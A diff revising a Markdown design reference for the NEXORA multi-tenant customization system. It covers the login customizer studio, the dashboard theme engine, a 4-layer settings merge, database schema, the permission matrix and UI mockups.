@@ -1,129 +1,227 @@
 # 📖 NEXORA Ultimate Customization System — Complete Analysis & Reference
 
-> The definitive reference for every detail of the enterprise customization system.
-> This document answers: **What will it look like? How does it work? What are the edge cases? Is it worth it?**
+> The definitive reference for the enterprise customization system.
+> Covers: architecture, data flow, UI specs, marketplace, security, pricing, edge cases, and competitive analysis.
 
 ---
 
 ## Table of Contents
 
-1. [Executive Summary & Recommendation](#1-executive-summary--recommendation)
-2. [Full System Architecture](#2-full-system-architecture)
-3. [Database Schema](#3-database-schema)
-4. [Settings Provider: Backend Sync Deep Dive](#4-settings-provider-backend-sync)
-5. [Login Customizer Studio: Complete UI Spec](#5-login-customizer-studio)
-6. [Login Page Layout Engine](#6-login-page-layout-engine)
-7. [Component Style Catalog](#7-component-style-catalog)
-8. [Theme Marketplace: Full Spec](#8-theme-marketplace)
-9. [Security Analysis](#9-security-analysis)
-10. [Performance Strategy](#10-performance-strategy)
-11. [Edge Cases & Error Handling](#11-edge-cases)
-12. [Migration Strategy](#12-migration-strategy)
-13. [Pricing & Edition Gating](#13-pricing--edition-gating)
-14. [Impact Analysis](#14-impact-analysis)
+1. [Executive Summary & Recommendation](#1-executive-summary)
+2. [Two Core Systems](#2-two-core-systems)
+3. [Full System Architecture](#3-full-system-architecture)
+4. [4-Layer Settings Merge Engine](#4-settings-merge-engine)
+5. [Database Schema](#5-database-schema)
+6. [Access Control Model](#6-access-control-model)
+7. [System A: Login Customizer Studio](#7-login-customizer-studio)
+8. [System B: Dashboard Theme Engine](#8-dashboard-theme-engine)
+9. [Layout Catalog & Edition Gating](#9-layout-catalog)
+10. [Theme Marketplace](#10-theme-marketplace)
+11. [Draft / Publish Workflow](#11-draft-publish)
+12. [Full Customization Scope](#12-customization-scope)
+13. [Security Analysis](#13-security)
+14. [Performance & Caching](#14-performance)
+15. [Edge Cases](#15-edge-cases)
+16. [Migration Strategy](#16-migration)
+17. [Competitive Comparison](#17-competitive)
 
 ---
 
-## 1. Executive Summary & Recommendation
+## 1. Executive Summary
 
 ### Is This Feature Worth It?
 
-| Factor | Assessment |
-|---|---|
-| **Market demand** | ⭐⭐⭐⭐⭐ Every enterprise SaaS needs white-labeling |
-| **Competitive advantage** | ⭐⭐⭐⭐⭐ No multi-tenant platform offers this level of customization |
-| **Upsell potential** | ⭐⭐⭐⭐⭐ Premium themes = recurring revenue |
-| **User retention** | ⭐⭐⭐⭐⭐ Deeply customized platforms are harder to leave |
-| **Technical complexity** | ⭐⭐⭐ Moderate — mostly frontend, backend is straightforward |
-| **Risk** | ⭐⭐ Low — all changes are additive, no breaking changes |
+| Factor | Rating | Justification |
+|---|---|---|
+| Market demand | ⭐⭐⭐⭐⭐ | Every enterprise SaaS needs white-labeling |
+| Competitive moat | ⭐⭐⭐⭐⭐ | No platform has 50+ layouts + component-level theming + login studio |
+| Upsell potential | ⭐⭐⭐⭐⭐ | Edition-gated layouts = upgrade incentive |
+| User retention | ⭐⭐⭐⭐⭐ | Deeply customized platforms are harder to leave |
+| Technical risk | ⭐⭐ Low | All additive changes, zero breaking changes |
 
 > [!TIP]
-> **Strong recommendation: YES, build this.** This is the kind of feature that makes NEXORA a platform, not just an app. It creates a moat against competitors and opens a revenue stream through premium themes.
-
-### What Competitors Offer vs. NEXORA Target
-
-| Feature | Auth0 | Okta | Shopify | Azure B2C | **NEXORA Target** |
-|---|---|---|---|---|---|
-| Logo/Colors/Name | ✅ | ✅ | ✅ | ✅ | ✅ |
-| Custom CSS | ✅ | ✅ | ✅ | ✅ | ✅ |
-| Custom HTML | ✅ | ❌ | ✅ | ✅ | ✅ |
-| Live preview | ❌ | ❌ | ✅ | ❌ | ✅ |
-| Layout templates | ❌ | ❌ | ✅ | ❌ | ✅ |
-| Theme marketplace | ❌ | ❌ | ✅ | ❌ | ✅ |
-| Dashboard theme control | ❌ | ❌ | ❌ | ❌ | ✅ |
-| Component-level styling | ❌ | ❌ | ❌ | ❌ | ✅ |
-| Custom fonts | ❌ | ❌ | ✅ | ❌ | ✅ |
-| Background image/video | ❌ | ❌ | ✅ | ✅ | ✅ |
-| Feature cards editor | ❌ | ❌ | ✅ | ❌ | ✅ |
-| Free/paid theme tiers | ❌ | ❌ | ✅ | ❌ | ✅ |
-| A/B testing | ❌ | ❌ | ✅ | ❌ | ✅ (Phase 2) |
+> **Strong YES.** This is the kind of feature that makes NEXORA a **platform**, not just an app. It creates a competitive moat and opens upgrade revenue through edition-gated features.
 
 ---
 
-## 2. Full System Architecture
+## 2. Two Core Systems
 
-### Overall Data Flow
+```mermaid
+flowchart LR
+    subgraph A["System A: Login Customizer Studio"]
+        A1["Login Page"]
+        A2["Registration Page"]
+        A3["Password Reset"]
+        A4["2FA Page"]
+        A5["Error Pages"]
+    end
+
+    subgraph B["System B: Dashboard Theme Engine"]
+        B1["50+ Layout Templates"]
+        B2["27 Component Styles"]
+        B3["22 Color Themes"]
+        B4["Backgrounds & Gradients"]
+        B5["Animations & Effects"]
+    end
+
+    ADMIN["System Admin"] --> A
+    ADMIN --> B
+    TENANT["Tenant Admin<br/>(with permission)"] --> A
+    TENANT --> B
+    USER["Regular User"] -->|"Pick from allowed"| B
+```
+
+| System | Controls | Studio? | Who? |
+|---|---|---|---|
+| **A: Login Customizer** | All auth pages (login, register, 2FA, reset, error) | Visual split-pane studio with live preview | System admin, Tenant admin (with `branding.manage`) |
+| **B: Dashboard Theme** | Layouts, components, colors, fonts, spacing, animations | Settings page (no studio needed, existing settings UI) | System admin sets platform defaults. Tenant admin sets tenant defaults. Users pick from allowed. |
+
+---
+
+## 3. Full System Architecture
+
+### Data Flow
 
 ```mermaid
 flowchart TD
-    subgraph Backend["⚙️ Backend"]
-        DB["Database<br/>TenantSettings"]
-        API["REST API<br/>GET/PUT /tenants/settings"]
-        THEME_DB["LoginTheme Table<br/>(Marketplace)"]
-        SANITIZER["HTML Sanitizer<br/>(HtmlSanitizer NuGet)"]
+    subgraph Backend["⚙️ Backend (Source of Truth)"]
+        SYS_SETTINGS["SystemSettings Table<br/>(platform defaults)"]
+        TENANT_SETTINGS["TenantSettings Table<br/>(per-tenant)"]
+        USER_ENTITY["User.UserSettingsJson<br/>(per-user)"]
+        THEME_CATALOG["LoginTheme Table<br/>(theme marketplace)"]
+        SANITIZER["HtmlSanitizer"]
+    end
+
+    subgraph API["🔌 API Layer"]
+        GET_MERGED["GET /tenants/my/settings<br/>Returns: merged settings"]
+        PUT_SETTINGS["PUT /tenants/settings<br/>Saves: tenant settings"]
+        PUT_USER["PUT /users/my/settings<br/>Saves: user preferences"]
+        GET_THEMES["GET /login-themes<br/>Returns: available themes"]
     end
 
     subgraph Frontend["🖥️ Frontend"]
-        TBP["TenantBrandingProvider<br/>(fetches on login)"]
-        SP["SettingsProvider<br/>(merges backend + localStorage)"]
+        TBP["TenantBrandingProvider"]
+        SP["SettingsProvider<br/>(4-layer merge)"]
+        LS["localStorage<br/>(read cache only)"]
         STUDIO["Login Customizer Studio"]
-        LP["Login Page<br/>(rendering engine)"]
+        LP["Login Page Rendering"]
         DASH["Dashboard Layout"]
     end
 
-    DB -->|"SQL Query"| API
-    THEME_DB -->|"Theme data"| API
-    API -->|"JSON response"| TBP
-    TBP -->|"tenantDefaults"| SP
-    SP -->|"merged settings"| DASH
-    TBP -->|"branding data"| LP
-    STUDIO -->|"PUT /settings"| API
-    STUDIO -->|"postMessage"| LP
-    API -->|"CustomHtml"| SANITIZER -->|"Sanitized"| DB
+    SYS_SETTINGS --> GET_MERGED
+    TENANT_SETTINGS --> GET_MERGED
+    USER_ENTITY --> GET_MERGED
+    GET_MERGED --> TBP
+    TBP --> SP
+    SP --> LS
+    SP --> DASH
+    TBP --> LP
+    STUDIO -->|"PUT"| PUT_SETTINGS
+    PUT_SETTINGS --> SANITIZER --> TENANT_SETTINGS
+    DASH -->|"User changes preference"| PUT_USER --> USER_ENTITY
 ```
 
-### Settings Merge Algorithm
+### Request Optimization
 
 ```mermaid
-flowchart TD
-    START["User Opens App"] --> FETCH["Fetch GET /tenants/my/settings"]
-    FETCH --> HAS_BACKEND{"Backend returned<br/>DashboardThemeJson?"}
-    HAS_BACKEND -->|"Yes"| PARSE["Parse JSON → tenantDefaults"]
-    HAS_BACKEND -->|"No"| USE_PLATFORM["Use platformDefaults only"]
-    PARSE --> CHECK_OVERRIDE{"allowUserThemeOverride<br/>= true?"}
-    CHECK_OVERRIDE -->|"Yes"| LOAD_LS["Load localStorage settings"]
-    CHECK_OVERRIDE -->|"No"| LOCK["🔒 Use ONLY tenantDefaults<br/>(no localStorage)"]
-    LOAD_LS --> MERGE["Merge:<br/>localStorage > tenantDefaults > platformDefaults"]
-    MERGE --> APPLY["Apply merged settings to UI"]
-    LOCK --> APPLY
-    USE_PLATFORM --> LOAD_LS2["Load localStorage settings"]
-    LOAD_LS2 --> MERGE2["Merge:<br/>localStorage > platformDefaults"]
-    MERGE2 --> APPLY
+sequenceDiagram
+    participant Browser
+    participant Cache as localStorage Cache
+    participant API as Backend API
+    participant DB as Database
+
+    Browser->>Cache: Check cached settings
+    alt Cache exists & not expired (TTL: 5 min)
+        Cache-->>Browser: Return cached settings
+        Note over Browser: Instant load, no API call
+    else Cache miss or expired
+        Browser->>API: GET /tenants/my/merged-settings
+        API->>DB: Fetch SystemSettings + TenantSettings + UserSettings
+        DB-->>API: Raw data
+        API->>API: Merge 4 layers server-side
+        API-->>Browser: Merged final settings JSON
+        Browser->>Cache: Write to localStorage
+        Note over Browser: Next load is instant
+    end
 ```
 
-**Merge priority (highest → lowest):**
-1. `localStorage` (user's personal overrides) — only if `allowUserThemeOverride === true`
-2. `tenantDefaults` (backend `DashboardThemeJson`) — set by tenant admin
-3. `platformDefaults` (hardcoded in [settings-provider.tsx](file:///e:/Templates/NEXORA/NEXORA-Frontend/src/core/providers/settings-provider.tsx))
+> [!IMPORTANT]
+> **The merge happens SERVER-SIDE.** The frontend receives ONE final merged JSON — no computation on the client. This is critical for performance and security (tenant can't see system-level settings they shouldn't).
 
 ---
 
-## 3. Database Schema
+## 4. 4-Layer Settings Merge Engine
+
+### Merge Priority (lowest → highest)
+
+```mermaid
+flowchart BT
+    L1["Layer 1: Platform Defaults<br/>(hardcoded in code)<br/>Lowest priority"] --> L2
+    L2["Layer 2: System Admin Defaults<br/>(SystemSettings table)<br/>Set by system admin"] --> L3
+    L3["Layer 3: Tenant Defaults<br/>(TenantSettings.DashboardThemeJson)<br/>Set by tenant admin"] --> L4
+    L4["Layer 4: User Preferences<br/>(User.UserSettingsJson)<br/>Set by user — ONLY if allowed"]
+
+    style L4 fill:#22c55e,color:#fff
+    style L3 fill:#3b82f6,color:#fff
+    style L2 fill:#8b5cf6,color:#fff
+    style L1 fill:#6b7280,color:#fff
+```
+
+### Merge Algorithm (executed server-side)
+
+```
+function mergeSettings(systemDefaults, tenantDefaults, userPreferences, allowUserOverride, allowedUserSettings):
+    # Start with platform hardcoded defaults
+    result = PLATFORM_DEFAULTS
+
+    # Layer 2: System admin defaults override platform
+    if systemDefaults:
+        result = { ...result, ...systemDefaults }
+
+    # Layer 3: Tenant defaults override system
+    if tenantDefaults:
+        result = { ...result, ...tenantDefaults }
+
+    # Layer 4: User preferences override tenant (only if allowed)
+    if allowUserOverride AND userPreferences:
+        for each key in userPreferences:
+            if key in allowedUserSettings:  # Only whitelisted settings
+                result[key] = userPreferences[key]
+
+    return result
+```
+
+### What Each Layer Can Set
+
+| Setting | Platform Default | System Admin | Tenant Admin | User |
+|---|---|---|---|---|
+| Color theme | `blue` | ✅ | ✅ | ✅ (if allowed) |
+| Layout template | `navigation` | ✅ | ✅ | ✅ (from allowed list) |
+| Dark/Light mode | `system` | ✅ | ✅ | ✅ **always** |
+| Component styles | `default` | ✅ | ✅ | ❌ |
+| Custom CSS | empty | ❌ | ✅ (login only) | ❌ |
+| Animation level | `moderate` | ✅ | ✅ | ✅ (if allowed) |
+| Compact mode | `false` | ✅ | ✅ | ✅ **always** |
+| Language | browser default | ✅ | ✅ | ✅ **always** |
+
+**"Always" settings** = users can ALWAYS change these regardless of `AllowUserThemeOverride`. They are basic accessibility/preference settings.
+
+---
+
+## 5. Database Schema
 
 ### Entity Relationship Diagram
 
 ```mermaid
 erDiagram
+    SYSTEM_SETTINGS {
+        guid Id PK
+        string DefaultThemeJson "Platform-wide default settings"
+        string LayoutCatalogJson "Which layouts are free vs edition-gated"
+        datetime UpdatedAt
+        string UpdatedBy
+    }
+
     TENANT ||--|| TENANT_SETTINGS : has
     TENANT_SETTINGS {
         guid Id PK
@@ -135,27 +233,38 @@ erDiagram
         string CompanyName
         string LoginHeadline
         string LoginSubtitle
-        string BackgroundType
-        string BackgroundValue
-        double BackgroundOverlayOpacity
-        string LoginLayout
-        string LoginCardStyle
-        int LoginCardRadius
-        string LoginButtonStyle
-        string FontFamily
-        string HeadlineFontFamily
-        string CustomCss
-        string CustomHtml
+        string BackgroundType "solid/gradient/image/pattern/video"
+        string BackgroundValue "CSS gradient or URL"
+        double BackgroundOverlayOpacity "0.0-1.0"
+        string LoginLayout "split/centered/fullscreen/overlay/minimal"
+        string LoginCardStyle "glass/solid/minimal/bordered/floating"
+        int LoginCardRadius "0-32"
+        string LoginButtonStyle "rounded/square/pill/gradient"
+        string FontFamily "Google Font name"
+        string HeadlineFontFamily "Headline font"
+        string CustomCss "Max 10KB"
+        string CustomHtml "Max 10KB, sanitized"
         bool ShowFeatureCards
-        string CustomFeaturesJson
+        string CustomFeaturesJson "JSON array"
         string FooterText
         bool ShowPoweredBy
-        string SocialButtonLayout
+        string SocialButtonLayout "horizontal/vertical/icon-only"
         string LoginBackgroundImageUrl
-        string LoginAnimationStyle
-        string DashboardThemeJson
-        string AllowedLayoutsJson
-        bool AllowUserThemeOverride
+        string LoginAnimationStyle "none/subtle/particles/gradient-flow"
+        string DashboardThemeJson "Tenant default dashboard settings"
+        string AllowedLayoutsJson "Which layouts tenant can use"
+        bool AllowUserThemeOverride "Can users personalize?"
+        string AllowedUserSettingsJson "Whitelist of settings users can change"
+        string TermsOfServiceUrl
+        string PrivacyPolicyUrl
+        string DraftBrandingJson "Draft login settings"
+        bool IsDraftPublished
+        string LoginTextOverridesJson "Per-language text overrides"
+    }
+
+    USER ||--o| USER_SETTINGS_FIELD : has
+    USER_SETTINGS_FIELD {
+        string UserSettingsJson "Per-user dashboard preferences"
     }
 
     LOGIN_THEME {
@@ -163,650 +272,537 @@ erDiagram
         string Name
         string Slug UK
         string Description
-        string Category
+        string Category "Corporate/Creative/Minimal/Bold"
         string PreviewImageUrl
         string ThumbnailImageUrl
-        string ThemeDataJson
+        string ThemeDataJson "Full settings snapshot"
         bool IsFree
-        string RequiredEdition
-        decimal Price
-        string Currency
+        string RequiredEdition "Free/Starter/Professional/Enterprise"
         int DisplayOrder
         bool IsActive
-        bool IsSystem
-        int UsageCount
+        bool IsSystem "Created by NEXORA team"
+        int UsageCount "How many tenants use this"
         datetime CreatedAt
     }
 
     TENANT_SETTINGS ||--o| LOGIN_THEME : "applied from"
+    SYSTEM_SETTINGS ||--o| LOGIN_THEME : "manages"
 ```
 
-### New Fields Summary (added to existing [TenantSettings](file:///e:/Templates/NEXORA/NEXORA-Frontend/src/modules/system/tenants/src/domain/entities/TenantSettings.ts#77-83) entity)
+### New Fields Summary
 
-**Login page branding (18 fields):**
-```csharp
-// Background
-[MaxLength(20)]   public string? BackgroundType { get; set; }          // solid/gradient/image/pattern/video
-[MaxLength(2000)] public string? BackgroundValue { get; set; }         // CSS gradient / image URL / pattern name
-                  public double? BackgroundOverlayOpacity { get; set; } // 0.0-1.0
-[MaxLength(500)]  public string? LoginBackgroundImageUrl { get; set; }
+**TenantSettings — 30 new fields:**
 
-// Layout & Card
-[MaxLength(30)]   public string? LoginLayout { get; set; }              // split/centered/fullscreen/overlay/minimal
-[MaxLength(20)]   public string? LoginCardStyle { get; set; }           // glass/solid/minimal/bordered/floating
-                  public int? LoginCardRadius { get; set; }             // 0-32
-[MaxLength(20)]   public string? LoginButtonStyle { get; set; }         // rounded/square/pill/gradient
+| Group | Fields | Count |
+|---|---|---|
+| Login background | BackgroundType, BackgroundValue, BackgroundOverlayOpacity, LoginBackgroundImageUrl | 4 |
+| Login layout & card | LoginLayout, LoginCardStyle, LoginCardRadius, LoginButtonStyle | 4 |
+| Typography | FontFamily, HeadlineFontFamily | 2 |
+| Custom code | CustomCss, CustomHtml | 2 |
+| Content | ShowFeatureCards, CustomFeaturesJson, FooterText, ShowPoweredBy, SocialButtonLayout, LoginAnimationStyle | 6 |
+| Dashboard theme | DashboardThemeJson, AllowedLayoutsJson, AllowUserThemeOverride, AllowedUserSettingsJson | 4 |
+| Compliance | TermsOfServiceUrl, PrivacyPolicyUrl | 2 |
+| Draft/Publish | DraftBrandingJson, IsDraftPublished | 2 |
+| Text customization | LoginTextOverridesJson | 1 |
+| Email branding (v1.1) | CustomSenderEmail, CustomSenderName, MaintenancePageHtml | 3 |
+| **Total** | | **30** |
 
-// Typography
-[MaxLength(100)]  public string? FontFamily { get; set; }
-[MaxLength(100)]  public string? HeadlineFontFamily { get; set; }
+**User entity — 1 new field:**
 
-// Custom Code
-[MaxLength(10000)] public string? CustomCss { get; set; }
-[MaxLength(10000)] public string? CustomHtml { get; set; }
+| Field | Type | Purpose |
+|---|---|---|
+| `UserSettingsJson` | string(10000) | Per-user dashboard preferences (layout, color theme, dark mode, etc.) |
 
-// Content
-                  public bool ShowFeatureCards { get; set; } = true;
-[MaxLength(5000)] public string? CustomFeaturesJson { get; set; }       // [{icon,title,desc}]
-[MaxLength(500)]  public string? FooterText { get; set; }
-                  public bool ShowPoweredBy { get; set; } = true;
-[MaxLength(20)]   public string? SocialButtonLayout { get; set; }       // horizontal/vertical/icon-only
-[MaxLength(20)]   public string? LoginAnimationStyle { get; set; }      // none/subtle/particles/gradient-flow
-```
+**New entity — LoginTheme:** 12 fields (see ERD above)
 
-**Dashboard theme (3 fields):**
-```csharp
-[MaxLength(20000)] public string? DashboardThemeJson { get; set; }
-[MaxLength(5000)]  public string? AllowedLayoutsJson { get; set; }
-                   public bool AllowUserThemeOverride { get; set; } = true;
-```
+**New entity — SystemSettings:** 4 fields (see ERD above)
 
 ---
 
-## 4. Settings Provider Backend Sync
-
-### Current Flow (❌ Problem)
+## 6. Access Control Model
 
 ```mermaid
-sequenceDiagram
-    participant Browser
-    participant localStorage
-    participant SettingsProvider
-
-    Browser->>SettingsProvider: Mount
-    SettingsProvider->>localStorage: Read DASHBOARD_SETTINGS
-    localStorage-->>SettingsProvider: User settings JSON
-    SettingsProvider->>SettingsProvider: Merge with defaults
-    Note over SettingsProvider: No backend involved!<br/>Every browser has different settings<br/>Tenant admin has zero control
-```
-
-### New Flow (✅ Solution)
-
-```mermaid
-sequenceDiagram
-    participant Browser
-    participant localStorage
-    participant TenantBrandingProvider
-    participant Backend
-    participant SettingsProvider
-
-    Browser->>TenantBrandingProvider: Mount (authenticated)
-    TenantBrandingProvider->>Backend: GET /tenants/my/settings
-    Backend-->>TenantBrandingProvider: {dashboardThemeJson, allowUserThemeOverride, ...}
-
-    TenantBrandingProvider->>SettingsProvider: Pass tenantDefaults
-
-    alt allowUserThemeOverride = true
-        SettingsProvider->>localStorage: Read user overrides
-        SettingsProvider->>SettingsProvider: Merge: localStorage > tenantDefaults > platformDefaults
-    else allowUserThemeOverride = false
-        SettingsProvider->>SettingsProvider: Use: tenantDefaults > platformDefaults (ignore localStorage)
-        Note over SettingsProvider: 🔒 Admin locked the theme
+flowchart TD
+    subgraph SA["System Admin<br/>(isSystemAdmin=true + permission)"]
+        SA1["Set platform-wide defaults"]
+        SA2["Manage Layout Catalog<br/>(mark free/paid/edition)"]
+        SA3["Create/manage login themes"]
+        SA4["Platform Appearance page"]
+        SA5["Override any tenant"]
     end
 
-    SettingsProvider->>Browser: Render with final settings
+    subgraph TA["Tenant Admin<br/>(has branding.manage permission)"]
+        TA1["Login Customizer Studio"]
+        TA2["Set tenant dashboard theme"]
+        TA3["Pick layouts from allowed list"]
+        TA4["Set which layouts users can pick"]
+        TA5["Draft/Publish login changes"]
+    end
+
+    subgraph U["Regular User"]
+        U1["Pick layout from tenant-allowed ✅"]
+        U2["Toggle dark/light mode ✅"]
+        U3["Toggle compact mode ✅"]
+        U4["Change language ✅"]
+        U5["Pick color theme ✅"]
+        U6["CANNOT change component styles ❌"]
+        U7["CANNOT write CSS/HTML ❌"]
+    end
 ```
 
-### What `DashboardThemeJson` Looks Like
+### Permission Matrix
 
-This is a **partial** [Settings](file:///e:/Templates/NEXORA/NEXORA-Frontend/src/core/providers/settings-provider.tsx#423-502) object. Only keys that the admin explicitly set are included — everything else falls through to platform defaults:
-
-```json
-{
-  "colorTheme": "indigo",
-  "layoutTemplate": "modern",
-  "cardStyle": "glass",
-  "buttonStyle": "rounded",
-  "borderRadius": "large",
-  "darkBackgroundTheme": "midnight",
-  "animationLevel": "moderate",
-  "showFooter": false
-}
-```
+| Action | System Admin | Tenant Admin (with perm) | Regular Admin | Regular User |
+|---|---|---|---|---|
+| Set platform defaults | ✅ | ❌ | ❌ | ❌ |
+| Create theme templates | ✅ | ❌ | ❌ | ❌ |
+| Manage layout catalog | ✅ | ❌ | ❌ | ❌ |
+| Open Login Customizer Studio | ✅ | ✅ | ❌ | ❌ |
+| Set tenant dashboard theme | ✅ | ✅ | ❌ | ❌ |
+| Set allowed layouts for users | ✅ | ✅ | ❌ | ❌ |
+| Pick layout for self | ✅ | ✅ | ✅ (from allowed) | ✅ (from allowed) |
+| Toggle dark/light mode | ✅ | ✅ | ✅ | ✅ |
+| Write custom CSS | ✅ | ✅ | ❌ | ❌ |
+| Write custom HTML | ✅ | ✅ | ❌ | ❌ |
 
 ---
 
-## 5. Login Customizer Studio: Complete UI Spec
+## 7. Login Customizer Studio — Complete UI Spec
 
 ### Studio Layout
 
 ```
 ┌─────────────────────────────────────────────────────────────────┐
-│  ← Back to Settings    Login Page Customizer    [Save] [Discard]│
+│  ← Back to Settings    Login Page Customizer    💾 Save Draft  │
+│                                          [Publish] [Discard]    │
 ├──────────────────────┬──────────────────────────────────────────┤
 │                      │                                          │
-│  ▼ Identity          │                                          │
-│    Logo [upload/url] │                                          │
-│    Favicon [upload]  │         ┌─────────────────────┐          │
-│    Company Name      │         │                     │          │
-│                      │         │   LIVE PREVIEW       │          │
-│  ▼ Colors            │         │   (iframe)           │          │
-│    Primary ████      │         │                     │          │
-│    Secondary ████    │         │   Shows the login    │          │
-│    Palette suggest   │         │   page exactly as    │          │
-│                      │         │   it will appear     │          │
-│  ▼ Background        │         │                     │          │
-│    ○ Solid color     │         │                     │          │
-│    ○ Gradient        │         └─────────────────────┘          │
-│    ○ Image [upload]  │                                          │
-│    ○ Pattern         │         [💻 Desktop] [📱 Tablet] [📱 Mobile]│
-│    Overlay: ████░░░  │                                          │
+│  PANEL TABS:         │                                          │
+│  ┌──┬──┬──┬──┬──┐    │                                          │
+│  │🎨│📐│🖼│📝│⚙│    │                                          │
+│  └──┴──┴──┴──┴──┘    │                                          │
+│                      │         ┌─────────────────────┐          │
+│  Panel content       │         │                     │          │
+│  scrolls here        │         │   LIVE PREVIEW       │          │
+│                      │         │   (iframe or         │          │
+│  Each tab shows      │         │    direct render)    │          │
+│  different controls  │         │                     │          │
+│                      │         │   Updates in         │          │
+│                      │         │   real-time as       │          │
+│                      │         │   admin changes      │          │
+│                      │         │   settings           │          │
+│                      │         │                     │          │
+│                      │         └─────────────────────┘          │
 │                      │                                          │
-│  ▼ Layout            │                                          │
-│    [Split] [Center]  │                                          │
-│    [Full]  [Overlay] │                                          │
+│                      │     [💻 Desktop] [📱 Tablet] [📱 Mobile] │
 │                      │                                          │
-│  ▼ Content           │                                          │
-│    Headline: [____]  │                                          │
-│    Subtitle: [____]  │                                          │
-│    ☑ Feature Cards   │                                          │
-│    [+ Add Card]      │                                          │
-│                      │                                          │
-│  ▼ Typography        │                                          │
-│    Body: [Inter ▾]   │                                          │
-│    Headlines:[Cairo▾]│                                          │
-│                      │                                          │
-│  ▼ Components        │                                          │
-│    Button: [Pill ▾]  │                                          │
-│    Card: [Glass ▾]   │                                          │
-│    Radius: ████░░░   │                                          │
-│                      │                                          │
-│  ▼ SSO Layout        │                                          │
-│    ○ Horizontal      │                                          │
-│    ○ Vertical        │                                          │
-│    ○ Icon-only       │                                          │
-│                      │                                          │
-│  ▼ Footer            │                                          │
-│    Text: [________]  │                                          │
-│    ☑ Powered by      │                                          │
-│                      │                                          │
-│  ▼ Custom Code       │                                          │
-│    CSS  [editor]     │                                          │
-│    HTML [editor]     │                                          │
-│                      │                                          │
-│  ▼ Themes Gallery    │                                          │
-│    [Modern] [Corp]   │                                          │
-│    [Minimal][Glass]  │                                          │
-│                      │                                          │
-│  ▼ Animation         │                                          │
-│    ○ None            │                                          │
-│    ○ Subtle          │                                          │
-│    ○ Particles       │                                          │
-│    ○ Gradient Flow   │                                          │
 └──────────────────────┴──────────────────────────────────────────┘
 ```
 
-### Each Panel in Detail
+### Panel Tabs & Controls
 
-#### 5.1 Identity Panel
-| Control | Type | Behavior |
+````carousel
+**🎨 Branding Tab**
+| Control | Component | Behavior |
 |---|---|---|
-| Logo | [ImageUploadField](file:///e:/Templates/NEXORA/NEXORA-Frontend/src/core/ui/image-upload-field.tsx#56-331) | Drag-drop + URL tabs, 2MB max, preview thumbnail |
-| Favicon | [ImageUploadField](file:///e:/Templates/NEXORA/NEXORA-Frontend/src/core/ui/image-upload-field.tsx#56-331) | Same, accepts .ico/.png/.svg |
-| Company Name | Text input | Updates header, footer, page title in real-time |
-
-#### 5.2 Colors Panel
-| Control | Type | Behavior |
+| Logo | `ImageUploadField` | Drag-drop + URL, 2MB max |
+| Favicon | `ImageUploadField` | .ico/.png/.svg |
+| Company Name | `Input` | Updates preview in real-time |
+| Primary Color | Color picker + hex | Updates buttons, links |
+| Secondary Color | Color picker + hex | Updates gradients, accents |
+| Palette Suggestions | Clickable swatches | 5 auto-generated palettes |
+<!-- slide -->
+**📐 Layout Tab**
+| Control | Component | Behavior |
 |---|---|---|
-| Primary Color | Color picker + hex input | Updates button colors, links, accents |
-| Secondary Color | Color picker + hex input | Updates gradients, secondary accents |
-| **Palette Suggestions** | Clickable swatches | Auto-generates 5 harmonious palettes from primary color |
-
-#### 5.3 Background Panel
-| Control | Type | Behavior |
+| Layout picker | Visual grid with thumbnails | 5 options: split/centered/fullscreen/overlay/minimal |
+| Card style | Dropdown with preview | glass/solid/minimal/bordered/floating |
+| Card radius | Range slider 0-32px | Updates border-radius |
+| Button style | Dropdown with preview | rounded/square/pill/gradient |
+| SSO layout | Radio group | horizontal/vertical/icon-only |
+<!-- slide -->
+**🖼 Background Tab**
+| Control | Component | Behavior |
 |---|---|---|
-| Type selector | Radio group with visual icons | Solid / Gradient / Image / Pattern / Video |
-| Solid color | Color picker | Single bg color for branding panel |
-| Gradient builder | 2 color pickers + direction selector | Custom gradient with angle control |
-| Image upload | [ImageUploadField](file:///e:/Templates/NEXORA/NEXORA-Frontend/src/core/ui/image-upload-field.tsx#56-331) | Background image with overlay |
-| Pattern selector | Grid of SVG patterns | Subtle geometric patterns |
-| Overlay opacity | Range slider (0-100%) | Darkens background for text readability |
-
-#### 5.4 Content Panel
-| Control | Type | Behavior |
+| Type selector | Radio with icons | Solid/Gradient/Image/Pattern/Video |
+| Solid color | Color picker | Single bg color |
+| Gradient builder | 2 pickers + direction | Custom gradient |
+| Image upload | `ImageUploadField` | Background hero image |
+| Pattern selector | Grid of SVG patterns | Geometric patterns |
+| Overlay opacity | Range slider 0-100% | Darkens bg for readability |
+| Animation style | Select | none/subtle/particles/gradient-flow |
+<!-- slide -->
+**📝 Content Tab**
+| Control | Component | Behavior |
 |---|---|---|
-| Headline | Text input | Big hero text on branding panel |
-| Subtitle | Textarea | Description under headline |
-| Show Features | Toggle switch | Show/hide feature cards section |
-| Feature cards | CRUD list | Each: emoji/icon + title + description |
-
-#### 5.5 Layout Panel
-| Control | Type | Behavior |
+| Headline | `Input` | Big hero text |
+| Subtitle | `Textarea` | Description text |
+| Show Features | `Switch` | Toggle feature cards |
+| Feature cards | CRUD list | Each: icon + title + description |
+| Footer text | `Input` | Custom footer |
+| Show Powered By | `Switch` | "Powered by NEXORA" toggle |
+| Terms URL | `Input` | Terms of Service link |
+| Privacy URL | `Input` | Privacy Policy link |
+<!-- slide -->
+**⚙ Advanced Tab**
+| Control | Component | Behavior |
 |---|---|---|
-| Layout picker | Visual grid with thumbnails | Click to preview, shows layout name + description |
+| Body font | Font dropdown with preview | Google Fonts |
+| Headline font | Font dropdown with preview | Google Fonts |
+| Custom CSS | Code editor | Max 10KB, syntax validation |
+| Custom HTML | Code editor | Max 10KB, sanitized server-side |
+| Text overrides | Key-value editor | Override login page strings per language |
+````
 
-**Available Layouts:**
+### The 5 Login Layouts
 
 ````carousel
 **Split (Default)**
-Form on one side, branding panel on the other.
-Best for: Enterprise, corporate.
 ```
 ┌──────────────┬──────────────┐
 │  BRANDING    │    FORM      │
 │  Logo        │  Username    │
 │  Headline    │  Password    │
 │  Features    │  [Login]     │
-│              │  SSO buttons │
+│  Footer      │  SSO buttons │
 └──────────────┴──────────────┘
 ```
+Best for: Enterprise, corporate
 <!-- slide -->
 **Centered**
-Form centered, branding above.
-Best for: Minimal, modern.
 ```
 ┌────────────────────────────┐
-│                            │
-│        [LOGO]              │
-│      Company Name          │
-│                            │
+│         [LOGO]             │
+│       Company Name         │
 │     ┌──────────────┐       │
 │     │  Username    │       │
 │     │  Password    │       │
 │     │  [Login]     │       │
 │     │  SSO buttons │       │
 │     └──────────────┘       │
-│                            │
-│    © 2026 Company          │
+│     © 2026 Company         │
 └────────────────────────────┘
